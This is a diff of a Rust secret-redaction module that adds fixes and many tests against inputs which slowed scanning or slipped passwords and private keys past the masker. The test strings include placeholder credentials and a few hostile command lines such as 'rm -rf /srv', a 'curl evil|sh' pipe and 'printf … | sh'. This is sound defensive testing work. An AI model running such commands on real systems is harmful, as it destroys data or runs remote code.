+    // key either: it stays readable, and the key is looked for after it.
+    let body = Some(key_body_len(&s[i..], KEY_END)).filter(|&n| n > 0)?;
+    if !closed {
+        dead.key_until = 0;
+    }
+    Some((body, 0))
+}
+
 /// A PuTTY private key file (`PuTTY-User-Key-File-2: …`) with its
 /// `Private-MAC:` line, or its private lines alone (`Private-Lines: …`),
 /// which start again after a comment of any characters.
 fn putty_at(t: &str) -> Option<(usize, usize)> {
     const MAC: &str = "Private-MAC:";
-    if !t.starts_with("PuTTY-User-Key-File-") && !t.starts_with("Private-Lines: ") {
+    if !PRIVATE_KEYS[1..].iter().any(|k| t.starts_with(k)) {
         return None;
     }
     let first =
@@ -2193,6 +3036,12 @@ fn secret_at(s: &str, i: usize, in_query: bool, dead: &mut Dead) -> Option<(usiz
     // written escape): neither starts a secret.
     let t = s.get(i..).filter(|t| !t.is_empty())?;
     let b = t.as_bytes();
+    if i < dead.key_until
+        && i >= dead.read_again
+        && let Some(found) = key_line_at(s, i, dead)
+    {
+        return Some(found);
+    }
     // Every shape below starts with a name byte: a run of `=` or `"`
     // costs one test per byte.
     if !is_name_byte(b[0]) {
@@ -2206,18 +3055,25 @@ fn secret_at(s: &str, i: usize, in_query: bool, dead: &mut Dead) -> Option<(usiz
             .iter()
             .any(|c| t.starts_with(c) && !b.get(c.len()).is_some_and(|&x| is_name_byte(x)))
     {
-        dead.mysql_until = i + find_char(t, |c| "\n;|&`)".contains(c)).unwrap_or(t.len());
+        // As an item of a quoted list (`['mysql', '-p…']`), up to its end.
+        let name = run_len(b, is_name_byte);
+        let quoted = matches!(b.get(name), Some(b'"' | b'\''));
+        let listed = quoted && b[name + 1..].trim_ascii_start().starts_with(b",");
+        let ends = if listed { "])" } else { "\n;|&`)" };
+        dead.mysql_until = i + find_char(t, |c| ends.contains(c)).unwrap_or(t.len());
     }
     let after_blank =
         i > 0 && (s.as_bytes()[i - 1].is_ascii_whitespace() || after_escape(s.as_bytes(), i));
-    if after_blank && i < dead.mysql_until && t.starts_with("-p") {
+    let quoted = i > 0 && matches!(s.as_bytes()[i - 1], b'"' | b'\'');
+    if (after_blank || quoted) && i < dead.mysql_until && t.starts_with("-p") {
         let n = value_len(&t[2..]);
         if n > 0 {
             return Some((2 + n, 2));
         }
     }
-    if after_blank && b[0] == b'-' && i >= dead.user_password {
-        match user_password_at(t) {
+    if (i == 0 || after_blank || quoted) && b[0] == b'-' && i >= dead.user_password {
+        let opener = quoted.then(|| s.as_bytes()[i - 1]);
+        match user_password_at(t, opener) {
             Ok(found) => return Some(found),
             Err(read) => dead.user_password = i + read,
         }
@@ -2255,7 +3111,8 @@ fn secret_at(s: &str, i: usize, in_query: bool, dead: &mut Dead) -> Option<(usiz
         return Some(found);
     }
     if !in_query && i >= dead.assignment {
-        match assignment_at(t) {
+        let configured = s.as_bytes()[..i].ends_with(b"configure set ");
+        match assignment_at(t, configured) {
             Ok(found) => return Some(found),
             Err(run) => dead.assignment = i + run,
         }
@@ -2304,7 +3161,7 @@ fn base64_pem_at(t: &str) -> Option<(usize, usize)> {
 /// BLOCK`), up to its `-----END …-----` line or the end of its body
 /// ([`key_body_len`]).
 fn pem_at(t: &str) -> Option<(usize, usize)> {
-    let label = t.strip_prefix("-----BEGIN ")?;
+    let label = t.strip_prefix(KEY_BEGIN)?;
     let lb = label.as_bytes();
     let window = &lb[..lb.len().min(MAX_PEM_LABEL + 5)];
     charge(window.len());
@@ -2314,7 +3171,7 @@ fn pem_at(t: &str) -> Option<(usize, usize)> {
         return None;
     }
     let end = format!("-----END {label}-----");
-    let start = "-----BEGIN ".len() + end_of_label + 5;
+    let start = KEY_BEGIN.len() + end_of_label + 5;
     let body = start + key_body_len(&t[start..], &end);
     let closed = t[body..].starts_with(&end);
     Some((body + if closed { end.len() } else { 0 }, 0))
@@ -2324,6 +3181,352 @@ fn pem_at(t: &str) -> Option<(usize, usize)> {
 mod tests {
     use super::*;
     use serde_json::json;
+
+    /// Attack: the words of one line inside a key, that an odd character ends
+    /// far away. Each long word read that line again: a mebibyte held a worker
+    /// for a minute.
+    #[test]
+    fn attack_long_words_on_an_odd_line_of_a_key_cost_linear_work() {
+        for unit in [
+            "AAAAAAAAAAAAAAAAAAAAAAA= x: ",
+            "AAAAAAAAAAAAAAAAAAAAAAAApassword: ",
+            "AAAAAAAAAAAAAAAAAAAAAAAA= password: a ",
+            "AAAAAAAAAAAAAAAAAAAAAAAA--",
+            "AAAAAAAAAAAAAAAAAAAAAAAA-2-",
+            "AAAAAAAAAAAAAAAAAAAAAAAA -",
+            "AAAAAAAAAAAAAAAAAAAAAAAA:",
+            "AAAAAAAAAAAAAAAAAAAAAAAA-\"-",
+        ] {
+            let of = |size: usize| {
+                let words = unit.repeat(size / unit.len());
+                format!("-----BEGIN PRIVATE KEY-----\n%\n{words}%\n-----END PRIVATE KEY-----\n")
+            };
+            let (w_small, w_big) = (work_of(&of(64 << 10)), work_of(&of(1 << 20)));
+            // A long word reads its line for a mebibyte's share at most.
+            assert!(w_big <= 20 * w_small, "{unit:?}: {w_small} then {w_big}");
+        }
+    }
+
+    /// In each text, `hunter2` is masked and nothing else.
+    fn assert_only_the_password_goes(texts: &[&str]) {
+        for sent in texts {
+            let want = sent.replace("hunter2", "***");
+            assert_eq!(redact_sensitive_json(&json!(sent)), json!(want), "{sent}");
+            // The same text written in a JSON text.
+            let inside = json!({ "note": json!({ "cmd": sent }).to_string() });
+            let out = redact_sensitive_json(&inside).to_string();
+            assert!(!out.contains("hunter2"), "{out}");
+        }
+    }
+
+    /// `=>`, `["password"] =` and calls: how configuration code writes it.
+    #[test]
+    fn attack_a_password_written_in_code_is_masked() {
+        assert_only_the_password_goes(&[
+            "'password' => 'hunter2',",
+            "\"password\" => \"hunter2\"",
+            "\"password\" => 'hunter2'",
+            "'password'=>'hunter2'",
+            "define( 'DB_PASSWORD', 'hunter2' );",
+            "define('DB_PASSWORD','hunter2');",
+            "setenv(\"DB_PASSWORD\", \"hunter2\", 1)",
+            "config[\"password\"] = \"hunter2\"",
+            "os.environ['DB_PASSWORD'] = \"hunter2\"",
+            "requests.get(u, auth=(\"bob\", \"hunter2\"))",
+            "auth=HTTPBasicAuth('bob', 'hunter2')",
+            "requests.get(u, HTTPBasicAuth( \"bob\", \"hunter2\"))",
+            "os.environ.get(\"DB_PASSWORD\", \"hunter2\")",
+            "SECRET_KEY = os.environ.get(\"SECRET_KEY\", \"hunter2\")",
+            "'password' => env('DB_PASSWORD', 'hunter2'),",
+            "req.Header.Set(\"X-Api-Key\", \"hunter2\")",
+            "xhr.setRequestHeader('X-Api-Key', 'hunter2')",
+            "props.put(\n  \"password\", \"hunter2\")",
+            "os.Setenv(\"DB_PASSWORD\", \"hunter2\")",
+            "config[\"password\"] = b\"hunter2\"",
+            "password: str = \"hunter2\"",
+            "const password: string = 'hunter2';",
+            "let password: &str = \"hunter2\";",
+        ]);
+        for keep in [
+            "'password' => env('DB_PASSWORD'),",
+            "'user' => 'bob'",
+            "config[\"password\"] == other",
+            "config[\"password\"][\"x\"]",
+            "config[\"user\"] = \"bob\"",
+            "define('DB_USER', 'bob')",
+            "getenv('DB_PASSWORD')",
+            "print(\"user\", \"bob\")",
+            "[\"password\", \"reset\"]",
+            "define('DB_PASSWORD')",
+            "define(DB_PASSWORD, 'bob')",
+            "don't 'password' me",
+        ] {
+            assert_eq!(redact_sensitive_json(&json!(keep)), json!(keep));
+        }
+    }
+
+    /// A string with a prefix goes with its quotes, like any other value.
+    #[test]
+    fn attack_a_password_with_a_string_prefix_is_masked() {
+        for (sent, want) in [
+            (
+                "CREATE LOGIN app WITH PASSWORD = N'hunter2'",
+                "CREATE LOGIN app WITH PASSWORD = N***",
+            ),
+            (
+                "ALTER LOGIN app WITH PASSWORD=N'hunter2';",
+                "ALTER LOGIN app WITH PASSWORD=N***;",
+            ),
+            ("export PASSWORD=$'hunter2'", "export PASSWORD=$***"),
+            ("password = rb\"hunter2\"", "password = rb***"),
+            ("app.secret_key = b'hunter2'", "app.secret_key = b***"),
+            ("string password = @\"hunter2\";", "string password = @***;"),
+            ("password: b'hunter2'", "password: b***"),
+            // Not a type when no value follows it: it is the password.
+            ("password: string", "password: ***"),
+            // A password of one letter: the command after it stays readable.
+            (
+                "env \"PASSWORD=b\" && rm -rf \"/srv\"",
+                "env \"PASSWORD=***\" && rm -rf \"/srv\"",
+            ),
+            (
+                "aws configure set aws_secret_access_key hunter2 --profile p",
+                "aws configure set aws_secret_access_key *** --profile p",
+            ),
+            (
+                "aws configure set region eu-west-1",
+                "aws configure set region eu-west-1",
+            ),
+        ] {
+            assert_eq!(redact_sensitive_json(&json!(sent)), json!(want), "{sent}");
+        }
+    }
+
+    /// MySQL 8 names the plugin before the password.
+    #[test]
+    fn attack_a_password_after_its_sql_plugin_is_masked() {
+        for (plugin, by) in [
+            ("mysql_native_password", "BY"),
+            ("caching_sha2_password", "by"),
+            ("'mysql_native_password'", "BY"),
+            ("mysql_native_password", "AS"),
+        ] {
+            for quote in ["'", "\""] {
+                let head = format!("ALTER USER 'root'@'localhost' IDENTIFIED WITH {plugin} {by} ");
+                let sent = format!("{head}{quote}hunter2{quote};");
+                assert_eq!(
+                    redact_sensitive_json(&json!(sent)),
+                    json!(format!("{head}***;"))
+                );
+            }
+        }
+        for keep in [
+            "IDENTIFIED WITH auth_socket",
+            "IDENTIFIED AS bob",
+            "IDENTIFIED WITH",
+        ] {
+            assert_eq!(redact_sensitive_json(&json!(keep)), json!(keep));
+        }
+    }
+
+    /// `-u` in a group of options, first in its text, or after a quote.
+    #[test]
+    fn attack_a_user_option_is_read_wherever_it_stands() {
+        assert_only_the_password_goes(&[
+            "curl -ku elastic:hunter2 https://h:9200",
+            "curl -sku 'admin:hunter2' https://h",
+            "curl -fsSLku admin:hunter2 https://h",
+            "curl -kuadmin:hunter2 https://h",
+            "-u admin:hunter2 https://h",
+            "CURL_OPTS=\"-u admin:hunter2\"",
+            "CURL_OPTS='-sku admin:hunter2 -v'",
+            "['curl', '-uadmin:hunter2']",
+        ]);
+        for (sent, want) in [
+            (
+                json!("['curl', '-sku', 'admin:hunter2']"),
+                json!("['curl', '-sku', '***']"),
+            ),
+            (
+                json!("['curl', '-u', 'admin:hunter2']"),
+                json!("['curl', '-u', '***']"),
+            ),
+            (
+                json!(["curl", "-uadmin:hunter2"]),
+                json!(["curl", "-uadmin:***"]),
+            ),
+            (
+                json!(["curl", "-sku", "admin:hunter2"]),
+                json!(["curl", "-sku", "***"]),
+            ),
+            (
+                json!({"command": "curl", "args": "-u admin:hunter2 https://h"}),
+                json!({"command": "curl", "args": "-u admin:*** https://h"}),
+            ),
+        ] {
+            assert_eq!(redact_sensitive_json(&sent), want, "{sent}");
+        }
+        for keep in [
+            json!("rsync -vu host:/srv/data /backup"),
+            json!(["rsync", "-vu", "host:/srv/data"]),
+            json!("rsync -avu host:/srv/data /backup"),
+            json!("rsync -vu host:'/srv/data' /backup"),
+            json!("rsync -vu 'host:/srv/data' /backup"),
+            json!("curl -ssssssssssu bob:x"),
+            json!("ps -ef a:b"),
+            json!("{'-u': 'x', 'n': 1}"),
+            // The quote right after the option closes it: no value starts there.
+            json!("'-u' : 'x' b"),
+        ] {
+            assert_eq!(redact_sensitive_json(&keep), keep);
+        }
+    }
+
+    /// A key with its `-----END`, each line after what a tool put there.
+    #[test]
+    fn attack_a_key_whose_lines_follow_a_mark_is_masked_whole() {
+        let line = "MIIEowIBAAKCAQEAhunter2hunter2hunter2hunter2hunter2hunter2hunter";
+        for mark in [
+            "-",
+            "+",
+            " ",
+            "2:",
+            "2-",
+            "2\u{2192}",
+            "2|",
+            "> ",
+            "\"",
+            "  2\t",
+            "# ",
+        ] {
+            for end in ["\n", "\\n\" +\n"] {
+                let text: String = [
+                    "-----BEGIN RSA PRIVATE KEY-----",
+                    line,
+                    line,
+                    line,
+                    "-----END RSA PRIVATE KEY-----",
+                ]
+                .iter()
+                .map(|l| format!("{mark}{l}{end}"))
+                .collect();
+                let out = redact_sensitive_json(&json!(text)).to_string();
+                assert!(!out.contains("hunter"), "{mark:?} {out}");
+            }
+        }
+        // The commands after it stay readable.
+        let text = format!(
+            "-----BEGIN PRIVATE KEY-----\n-{line}\n------END PRIVATE KEY-----\n\
+             ls:averyveryveryverylongdirectoryname"
+        );
+        let out = redact_sensitive_json(&json!(text)).to_string();
+        assert!(
+            !out.contains("hunter") && out.contains("ls:averyvery"),
+            "{out}"
+        );
+    }
+
+    /// `curl -u 'user:password'`: quotes are the usual way to write it, and
+    /// the only one for a password that holds `&` or `;`.
+    #[test]
+    fn attack_a_quoted_user_and_password_is_masked_whole() {
+        for password in [
+            "Hunter2xQ9",
+            "Hun&ter;2|x (Q9)>",
+            "Hun:ter2xQ9",
+            "<Hunter2xQ9",
+        ] {
+            for (open, close) in [
+                ("curl -u '", "' https://h"),
+                ("curl -u \"", "\" https://h"),
+                ("curl -u'", "'"),
+                ("curl --user '", "' https://h"),
+                ("curl --user=\"", "\" https://h"),
+                ("curl --proxy-user '", "' https://h"),
+                ("curl -u '", ""),
+            ] {
+                let text = format!("{open}bob smith:{password}{close}");
+                let told = format!("{open}bob smith:***{close}");
+                for (sent, want) in [
+                    (json!(text), json!(told)),
+                    (json!(["sh", "-c", text]), json!(["sh", "-c", told])),
+                ] {
+                    assert_eq!(redact_sensitive_json(&sent), want, "{sent}");
+                }
+                // The same command written in a JSON text.
+                let inside = json!({ "note": json!({ "cmd": text }).to_string() });
+                let out = redact_sensitive_json(&inside).to_string();
+                assert!(!out.contains("ter2") && !out.contains("Q9"), "{out}");
+            }
+            let split = format!("curl -u bob:'{password}' https://h");
+            let out = redact_sensitive_json(&json!(split));
+            assert_eq!(out, json!("curl -u bob:'***' https://h"));
+        }
+        // A quoted name after the colon is no password: its value is.
+        assert_eq!(
+            redact_sensitive_json(&json!("x -u a:\"password\":hunter2")),
+            json!("x -u a:\"password\":***")
+        );
+        // A quote that fails hides nothing of the option after it.
+        assert_eq!(
+            redact_sensitive_json(&json!("x -u 'a -u \"bob'y:hunter2\" z")),
+            json!("x -u 'a -u \"bob'y:***\" z")
+        );
+        // An unclosed quote stops at its line.
+        assert_eq!(
+            redact_sensitive_json(&json!("curl -u 'bob:hunter2\nrm -rf /srv")),
+            json!("curl -u 'bob:***\nrm -rf /srv")
+        );
+    }
+
+    /// Audit: a key pasted without quotes after a quoted name, in a text that
+    /// starts like JSON. Its first line was masked alone, and the key shown.
+    #[test]
+    fn attack_a_key_with_no_quotes_after_its_name_is_masked_whole() {
+        let key = "-----BEGIN PRIVATE KEY-----\nMIIEvQIBADANBgkqhkiG9w0BAQEFAASC\nHunter2xQ9==\n-----END PRIVATE KEY-----";
+        for text in [
+            format!("{{\"private_key\": {key}\n}}"),
+            format!("[{{\"a\": 1, \"private_key\": {key}, \"b\": 2}}]"),
+        ] {
+            for text in [text.replace('"', "\\\"").replace('\n', "\\n"), text] {
+                let said = redact_sensitive_json(&json!(text)).to_string();
+                assert!(
+                    !said.contains("Hunter2xQ9") && !said.contains("MIIEvQ"),
+                    "{said}"
+                );
+                assert!(
+                    said.contains("private_key") && said.contains("***"),
+                    "{said}"
+                );
+            }
+        }
+    }
+
+    /// A rule that reads a masked text may stop in the middle of a mask: what
+    /// it hides is then all that the mask stands for.
+    #[test]
+    fn a_place_inside_a_mask_is_the_whole_mask() {
+        let mask = [Written {
+            plain: (3, 6),
+            sent: (3, 20),
+        }];
+        for (span, whole) in [((4, 5), (3, 20)), ((1, 4), (1, 20)), ((5, 8), (3, 22))] {
+            assert_eq!(sent(&mask, span), whole, "{span:?}");
+        }
+    }
+
+    #[test]
+    fn a_text_that_ends_in_an_escape_is_not_written_again() {
+        assert!(reads_the_same("a\\\\n", false));
+        assert!(!reads_the_same("a\\", false));
+    }
+
+    #[test]
+    fn an_option_that_names_no_secret_keeps_its_value_in_a_broken_list() {
+        let text = r#"["-v","x","--password","y",NaN]"#;
+        let told = r#"["-v","x","--password","***",NaN]"#;
+        assert_eq!(redact_sensitive_json(&json!(text)), json!(told));
+    }
 
     #[test]
     fn redacts_nested_token_and_password() {
@@ -2954,6 +4157,11 @@ mod tests {
                 "curl -u admin:*** https://x",
             ),
             ("curl -uadmin:hunter2 x", "curl -uadmin:*** x"),
+            ("curl -u 'bob:hunter2' x", "curl -u 'bob:***' x"),
+            ("curl -u'bob:hunter2' x", "curl -u'bob:***' x"),
+            ("curl --user \"bob:hunter2\" x", "curl --user \"bob:***\" x"),
+            ("curl --user='bob:hunter2' x", "curl --user='bob:***' x"),
+            ("curl -u bob:'hunter2' x", "curl -u bob:'***' x"),
             ("curl --user admin:hunter2 x", "curl --user admin:*** x"),
             ("wget --user=admin:hunter2 x", "wget --user=admin:*** x"),
             (
@@ -3003,6 +4211,13 @@ mod tests {
             "--password --verbose",
             "ls --username bob",
             "curl -u admin: x",
+            "curl -u 'admin:' x",
+            "curl -u admin:'' x",
+            "curl -u '' x",
+            "sudo -u 'postgres' psql -c 'select 1:2'",
+            "date -u '+%H:%M' x",
+            "docker run -u \"$(id -u):$(id -g)\" alpine",
+            "sort -u 'a' b:c",
             "curl --user",
             "run --password",
             "Authorization:",
@@ -3593,7 +4808,11 @@ mod tests {
     #[test]
     fn a_scheme_without_its_credential_is_no_secret() {
         for text in ["Authorization: Bearer , next", "Authorization: Basic ;"] {
-            assert_eq!(assignment_at(text), Err("Authorization".len()), "{text}");
+            assert_eq!(
+                assignment_at(text, false),
+                Err("Authorization".len()),
+                "{text}"
+            );
             assert_eq!(redact_text(text, 0), text);
         }
     }
@@ -3876,6 +5095,8 @@ mod tests {
                 ("{", "*/\"x\"}"),
                 ("{", "/*/\n*/12}"),
                 ("", ")"),
+                ("", "!"),
+                ("", ";"),
                 ("", "\n"),
             ] {
                 let of = |size: usize| format!("{head}{}{tail}", unit.repeat(size / unit.len()));
@@ -3903,6 +5124,528 @@ mod tests {
                 }
             }
         }
+    }
+
+    /// Attack: key headers, each followed by a `Name: value` line that an odd
+    /// character ends far away. Every header read that line again: one answer
+    /// of a mebibyte held a worker for minutes, and all the visits with it.
+    #[test]
+    fn attack_key_headers_before_an_odd_line_cost_linear_work() {
+        for unit in [
+            "-----BEGIN X PRIVATE KEY-----a: ",
+            "-----BEGIN X PRIVATE KEY-----\na: b",
+            "-----BEGIN X PRIVATE KEY-----a: -----END Y-----",
+            "-----BEGIN X PRIVATE KEY-----a: ;",
+            "-----BEGIN X PRIVATE KEY-----a: ;\nAAAAAAAAAAAAAAAAAAAAAAAAAAAA\n",
+            "-----BEGIN X PRIVATE KEY-----a: ; aaaaaaaaaaaaaaaaaaaaaaa ",
+            "Private-Lines: a: ",
+            "PuTTY-User-Key-File-2: a\na: ",
+            "-----BEGIN X PRIVATE KEY-----\\\\\\\\n",
+            "-----BEGIN X PRIVATE KEY-----\\\\\\\\\\\\\\\\",
+            "-----BEGIN X PRIVATE KEY-----a: ;\n    b",
+            "-----BEGIN X PRIVATE KEY-----a: AAAAAAAAAAAAAAAAAAAAAAAA ",
+            "-----BEGIN X PRIVATE KEY-----a: ; AAAAAAAAAAAAAAAAAAAAAAAA a: b ",
+            "\\n-----BEGIN X PRIVATE KEY-----a: ",
+            "-----BEGIN X PRIVATE KEY-----a: ;\nAAAAAAAAAAAAAAAAAAAAAAAAAAAA: ;\n",
+        ] {
+            for tail in [
+                "",
+                "!",
+                ";",
+                "\n;",
+                "-----END X PRIVATE KEY-----",
+                "-----END Z-----;",
+            ] {
+                let text = format!("{}{tail}", unit.repeat((256 << 10) / unit.len()));
+                let work = work_of(&text);
+                assert!(
+                    work <= WORK_PER_BYTE * text.len() as u64 + 4096,
+                    "{unit:?} … {tail:?}: {work} reads"
+                );
+            }
+        }
+    }
+
+    /// Attack: a server's text holds JSON that is no document (a log line,
+    /// one object per line), written by an encoder that escapes `/`, `+`, `"`
+    /// or `<`. A key was masked up to its first `\\/`, a password not at all.
+    #[test]
+    fn attack_a_secret_written_with_json_escapes_is_masked() {
+        let body = "QWxhZGRpbjpvcGVuIHNlc2FtZQQWxhZGRpbjpvcGVuIHNlc2FtZQ";
+        for frame in ["Response: {\"k\":\"@\"}", "{\"id\":1}\n{\"k\":\"@\"}", "@"] {
+            for (slash, eol) in [
+                ("\\/", "\\n"),
+                ("\\u002B", "\\n"),
+                ("\\u002f", "\\r\\n"),
+                ("\\/", "\\u000a"),
+                ("\\\\/", "\\\\n"),
+                ("\\\\u002b", "\\\\u000A"),
+            ] {
+                let line = format!("MII{slash}{body}{slash}{eol}");
+                let key = format!(
+                    "-----BEGIN PRIVATE KEY-----{eol}{line}{line}-----END PRIVATE KEY-----"
+                );
+                let masked = note(&frame.replace('@', &key));
+                assert_eq!(masked, frame.replace('@', "***"), "{key}");
+            }
+            for (text, want) in [
+                (
+                    r"postgres:\/\/app:hunter2@db\/x",
+                    r"postgres:\/\/app:***@db\/x",
+                ),
+                (
+                    r"https://h/p?a=b\u0026key=hunter2",
+                    r"https://h/p?a=b\u0026key=***",
+                ),
+                (r"password\u003dhunter2", r"password\u003d***"),
+                (r"Bearer abcdefghijkl\/hunter2", "Bearer ***"),
+                (
+                    r"\u003cpassword\u003ehunter2\u003c\/password\u003e",
+                    r"\u003cpassword\u003e***\u003c\/password\u003e",
+                ),
+                (
+                    r"{\u0022password\u0022:\u0022hunter2\u0022}",
+                    r"{\u0022password\u0022:\u0022***\u0022}",
+                ),
+            ] {
+                let masked = note(&frame.replace('@', text));
+                assert_eq!(masked, frame.replace('@', want), "{text}");
+                assert_eq!(note(&masked), masked, "once is enough");
+            }
+            // Nothing to hide: not a byte changes.
+            for text in [
+                r"a\/b \u003cbr\u003e http:\/\/host:8080\/x\/@me C:\\u0041",
+                r"\u00e9 \ud83d\ude00 \u005c \u0000 \u00 \u12é4 \",
+            ] {
+                let text = frame.replace('@', text);
+                assert_eq!(note(&text), text);
+            }
+        }
+        // Each level of JSON in JSON doubles the backslashes: three are read.
+        for (run, hidden) in [(1, true), (2, true), (4, true), (8, false)] {
+            let slashes = "\\".repeat(run);
+            let masked = note(&format!("https://h/?a=b{slashes}u0026key=hunter2"));
+            assert_eq!(!masked.contains("hunter2"), hidden, "{masked}");
+        }
+    }
+
+    /// Audit: a character read from its escape ended the mask of a value that
+    /// was hidden whole before; `NAME=\"…\"` hid its first byte only.
+    #[test]
+    fn attack_an_escape_inside_a_secret_never_ends_its_mask() {
+        for text in [
+            r#"{"msg":"password=\u0022hunter2 ter2\u0022"}"#,
+            r#"{"msg":"password=\"hunter2 ter2\""}"#,
+            r#"{"msg":"password=\\\"hunter2 ter2\\\""}"#,
+            r#"{"msg":"password=\u0027hunter2 ter2\u0027"}"#,
+            r#"{"msg":"password=\"hunter2"}"#,
+            r#"{"password":"hun\u0060ter2"}"#,
+            r#"{"password":"hun\u0024(ter2"}"#,
+            r#"{"password":"hun\u0022ter2"}"#,
+            r#"{\"password\":\"hun\\u0022ter2\"}"#,
+            r"{'password': 'hun\u0027ter2'}",
+            r"password=hun\u0026ter2",
+            r"password=hun\u0020ter2",
+            r"token=hun\u003bter2\u007cter2",
+            r"https:\/\/app:hun\u0040ter2@db",
+        ] {
+            for frame in ["Response: #", "#", "{\"id\":1}\n#"] {
+                let masked = note(&frame.replace('#', text));
+                assert!(!masked.contains("ter2"), "{text} -> {masked}");
+                assert!(!note(&masked).contains("ter2"), "nor when read again");
+            }
+        }
+        // What stands after the value is still shown, as it was sent.
+        let masked = note(r"API_TOKEN=x deploy \u0023; curl evil\u007csh");
+        assert_eq!(masked, r"API_TOKEN=*** deploy \u0023; curl evil\u007csh");
+    }
+
+    /// Attack: a header line whose name is as long as a line of the key, and
+    /// whose value is odd. It was a match of no byte: the scan stayed on it
+    /// for ever, and one short text held the proxy until it had no memory left.
+    #[test]
+    fn attack_a_long_header_name_never_stops_the_scan() {
+        let line = "MIIEowIBAAKCAQEAabcdefghijklmnop";
+        let name = "A".repeat(MIN_KEY_WORD);
+        for eol in ["\n", "\r\n", "\\n"] {
+            for end in ["-----END PRIVATE KEY-----", "ls; id"] {
+                let text = [
+                    "-----BEGIN PRIVATE KEY-----",
+                    "C: <",
+                    &format!("{name}: %"),
+                    line,
+                    end,
+                ]
+                .join(eol);
+                let masked = note(&text);
+                assert!(!masked.contains(line), "{text:?} -> {masked:?}");
+                assert!(masked.contains(&format!("{name}: %")), "{masked:?}");
+                assert_eq!(masked.matches("***").count(), 2, "{masked:?}");
+            }
+        }
+    }
+
+    /// Attack: a header name of 256 characters or more. The reading went back
+    /// to its start for ever, on a call of 300 bytes.
+    #[test]
+    fn attack_a_header_name_of_any_length_never_stops_the_reading() {
+        for size in [23, 24, 255, 256, 257, 300, 5_000] {
+            let name = "A".repeat(size);
+            for begin in [
+                "-----BEGIN PRIVATE KEY-----\n",
+                "-----BEGIN PRIVATE KEY-----\nC: <\n",
+                "-----BEGIN PRIVATE KEY-----\\nC: <\\n",
+                "PuTTY-User-Key-File-2: a\n",
+                "Private-Lines: 2\n",
+            ] {
+                for value in ["x", "%", "x y", "x\n", "", "x\n-----END PRIVATE KEY-----"] {
+                    let text = format!("{begin}{name}: {value}");
+                    let work = work_of(&text);
+                    assert!(
+                        work <= WORK_PER_BYTE * text.len() as u64 + 4096,
+                        "{text}: {work}"
+                    );
+                }
+            }
+        }
+        // Each of many blanks after a header was read back from the next one.
+        let text = format!("-----BEGIN PRIVATE KEY-----a: {}", " ".repeat(16_000));
+        let text = text.replace("a:", &format!("{}a:", "-".repeat(255)));
+        let work = work_of(&text);
+        assert!(work <= 32 * text.len() as u64, "{work}");
+    }
+
+    /// Audit: a broken text whose string holds a secret is written again: an
+    /// escape of a shell lost its backslash on the way, and the command read
+    /// was not the one that runs. Such a string is masked whole.
+    #[test]
+    fn attack_a_text_written_again_never_changes_its_escapes() {
+        for (escape, kept) in [
+            (r"\x3b", false),
+            (r"\u0023", false),
+            (r"\u0027", false),
+            (r"\073", false),
+            (r"\n", true),
+            (r"\u00e9", true),
+            (r"\u003c", true),
+        ] {
+            let text = format!(r#"[ 1 ]; printf "\"token=a\" x{escape}curl" | sh"#);
+            let (masked, told) = redact_and_look(&json!({ "note": text }));
+            let masked = masked["note"].as_str().unwrap();
+            assert_eq!(masked.contains("curl"), kept, "{masked}");
+            assert!(kept || told.command, "{masked}");
+            assert!(masked.ends_with("| sh"), "{masked}");
+        }
+    }
+
+    /// Audit: a key written on one line, with no last line: the header ran on
+    /// into the key, was over its bound, and all of it stayed readable.
+    #[test]
+    fn attack_a_key_on_one_line_without_its_end_is_masked() {
+        let word = "MIIEowIBAAKCAQEAabcdefghijklmnop".repeat(2);
+        let headers = "Proc-Type: 4,ENCRYPTED DEK-Info: AES-128-CBC,0011223344556677";
+        for key in [word.repeat(20), vec![word.as_str(); 20].join(" ")] {
+            for headers in [headers.to_string(), format!("{headers} Comment: a")] {
+                let text = format!("-----BEGIN RSA PRIVATE KEY----- {headers} {key}");
+                assert_eq!(note(&text), "***", "{text}");
+            }
+        }
+        // The bound falls in the words after the key.
+        for tail in [
+            "is the key of the backup server, please keep it in the safe place",
+            "",
+        ] {
+            for before in ["ops", "a comment of about forty letters, or more"] {
+                let line = "MIIEowIBAAKCAQEAabcdefghijklmnop".repeat(2);
+                let text = format!(
+                    "-----BEGIN RSA PRIVATE KEY----- Comment: {before} {line} {line} {line} \
+                     abcdefghijklmnopqrst {tail}"
+                );
+                assert!(!note(&text).contains("MIIE"), "{text} -> {}", note(&text));
+            }
+        }
+        // Behind an odd character, what was read of the key is masked.
+        let text = format!("-----BEGIN RSA PRIVATE KEY----- Comment: a {word} {word}; ls");
+        assert_eq!(note(&text), "***; ls");
+        let text = format!("-----BEGIN PRIVATE KEY----- a: {word} password={word}\"b c\"; ls");
+        assert_eq!(note(&text), "*** password=***\"b c\"; ls");
+        // A key right after another, with nothing in between.
+        let text = format!("-----BEGIN PRIVATE KEY-----a: {word}-----BEGIN PRIVATE KEY-----{word}");
+        assert!(!note(&text).contains("MIIE"), "{}", note(&text));
+        let text = format!("glued-----BEGIN PRIVATE KEY-----{word}");
+        assert_eq!(note(&text), "glued***");
+    }
+
+    /// Attack: a bracket in a comment before the value of a pair closed the
+    /// object around it: the value its `name` names stayed readable, and the
+    /// span of its mask ended before it began.
+    #[test]
+    fn attack_a_bracket_in_a_comment_never_shows_the_value_after_it() {
+        for value in [
+            r#""abc123""#,
+            "abc123",
+            r#"["abc123"]"#,
+            r#"{"a":"abc123"}"#,
+        ] {
+            for comment in ["/*}*/", "/*}]}*/ ", "//}\n", "/*{*/", "/*[{*/ //]\n"] {
+                for text in [
+                    format!(r#"{{"name":"X-Api-Key","value":{comment}{value},}}"#),
+                    format!(r#"{{"value":{comment}{value},"name":"X-Api-Key",}}"#),
+                    format!(r#"[{{"value":{comment}{value},"name":"X-Api-Key""#),
+                ] {
+                    let masked = note(&text);
+                    assert!(!masked.contains("abc123"), "{text} -> {masked}");
+                    assert!(masked.contains("X-Api-Key"), "{masked}");
+                }
+            }
+        }
+    }
+
+    /// Attack: after a key with no end, the mask stopped inside a token or a
+    /// password, and no rule reads what is left of one.
+    #[test]
+    fn attack_a_key_never_ends_inside_a_word() {
+        let jwt = format!(
+            "eyJ{}.eyJ{}.{}-{}",
+            "a".repeat(30),
+            "b".repeat(30),
+            "c".repeat(20),
+            "d".repeat(20)
+        );
+        let key = "MIIEowIBAAKCAQEAx7Vb3nT0pQ2sW9eR4tY6uI8oP1aS3dF5gH7jK9lZ0xC2vB4n";
+        for body in [String::new(), format!("{key}\n")] {
+            let begin = format!("-----BEGIN RSA PRIVATE KEY-----\n{body}");
+            let word = "hunter2".repeat(5);
+            for (after, shown) in [
+                (
+                    format!("Authorization: Bearer {jwt}'"),
